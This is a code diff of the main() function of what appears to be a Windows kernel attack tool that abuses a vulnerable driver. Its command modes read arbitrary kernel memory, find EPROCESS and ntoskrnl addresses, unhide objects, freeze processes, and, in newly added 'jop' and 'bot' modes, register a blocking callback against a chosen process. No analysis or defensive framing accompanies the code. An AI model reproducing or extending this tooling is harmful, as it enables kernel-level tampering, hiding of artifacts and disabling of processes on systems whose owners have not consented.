@@ -8,15 +8,16 @@ int main(int argc, char** argv) {
     VulnerableDriver driver;
 
     kerneloffsets offsets = { 0 };
+    driver.EnablePrimitives();
 
-    if (!initoffset(offsets, false)) {
+    if (!initoffset(driver, offsets, false)) {
         printf("offsets init failed, likely missing the attached dlls.\n");
         return 1;
     }
 
 
 
-    driver.EnablePrimitives();
+    
 
     UINT64 eprocesslocation = driver.GetEPROCESS();
     if (eprocesslocation == 0)
@@ -45,9 +46,9 @@ int main(int argc, char** argv) {
 
     string mode = argv[1];
     if (mode == "dummy") {
-        
+
         HANDLE getthreadHandle = createdummyThread();
-        initoffset(offsets, true); //if someone ever makes this faster make sure u add sleep (1000) here so the thread can suspend
+        initoffset(driver, offsets, true); //if someone ever makes this faster make sure u add sleep (1000) here so the thread can suspend
 
         DWORD tid = GetThreadId(getthreadHandle);
         if (getthreadHandle == (HANDLE)-1)
@@ -63,7 +64,7 @@ int main(int argc, char** argv) {
 
         UINT64 stackbase = stackbasefinder(driver, tidaddr, offsets);
         printf("stack base of thread: %llx\n", stackbase);
-        
+
         UINT64 ntobase = getntoskrnlbase(driver, offsets);
         printf("nroskrnlbase: %llx\n", ntobase);
 
@@ -85,7 +86,7 @@ int main(int argc, char** argv) {
     }
 
 
-    else if (mode == "unhide" && argc == 3) { 
+    else if (mode == "unhide" && argc == 3) {
         UINT64 addr = stoull(argv[2], nullptr, 16);
         unhidebyaddr(driver, addr, offsets);
         printf("patched! \n");
@@ -106,7 +107,7 @@ int main(int argc, char** argv) {
     else if (mode == "read") {
         uint64_t addr = stoull(argv[2], nullptr, 16);
         uint8_t buf[64] = { 0 };
-        driver.Read((UINT64*) & buf, addr, sizeof(buf));
+        driver.Read((UINT64*)&buf, addr, sizeof(buf));
         for (int i = 0; i < 64; i++) {
             printf("%02X ", buf[i]);
             if ((i + 1) % 16 == 0) printf("\n");
@@ -130,6 +131,16 @@ int main(int argc, char** argv) {
     else if (mode == "unfreeze") {
         UINT64 pid = stoi(argv[2]);
         UnfreezeProcess(driver, pid, offsets);
+    }
+    else if (mode == "jop") { //this one spawns a zombie process, so i need this. dont do this on a network drive!
+        argv[1] = (char*)"bot"; 
+        driver.CleanUp();
+        _execv(argv[0], argv);
+    }
+    else if (mode == "bot") {
+        DWORD pid = stoi(argv[2]);
+        UINT64 eprocess = getprocessbypid(driver, pid, offsets);
+        RegisterBlockingCallback(driver, offsets, eprocess);
     }
 
 
